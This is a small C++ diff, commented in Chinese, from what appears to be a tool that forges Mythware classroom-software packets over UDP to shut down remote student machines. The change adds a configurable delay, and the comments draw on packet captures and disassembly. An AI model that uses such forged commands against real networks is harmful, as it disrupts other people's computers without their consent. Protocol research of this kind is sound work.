@@ -143,7 +143,7 @@ static bool SendCOMDEnvelope(UINT32 ipaddr, const void* payload, size_t payloadS
 	Socket->SetDest(ipaddr, DestPort);      // ipaddr 约定为 InetStringToNumber() 的数值形式
 	return SendUDPData(buffer.data(), buffer.size());
 }
-bool SendRemoteShutdown(UINT32 ipaddr, DWORD type, std::wstring Content) {
+bool SendRemoteShutdown(UINT32 ipaddr, DWORD type, std::wstring Content, DWORD delay) {
 	using namespace Mythware;
 	COMDPackShutdownPayload payload = {};
 	// 文本区是定长 WCHAR[256]，必须留结尾 '\0'；超长内容直接拒绝，不静默截断。
@@ -153,7 +153,7 @@ bool SendRemoteShutdown(UINT32 ipaddr, DWORD type, std::wstring Content) {
 	payload.Base.category   = 0x200;   // 应用命令（学生端 sub_44A490 分支）
 	payload.Base.flags      = 0;
 	payload.cmdId           = type;
-	payload.delay           = 0;       // 立即执行；抓包样本是 15 秒倒计时
+	payload.delay           = delay;       // 默认立即执行；抓包样本是 15 秒倒计时
 	// 抓包样本（同时带提示文本）该字段为 1，无文本时取 0（与 test.py 一致）；
 	// 字段含义未在抓包/IDB 中确认，仅按“有文本=1”复现该样本。
 	payload.field_14        = Content.empty() ? 0 : 1;
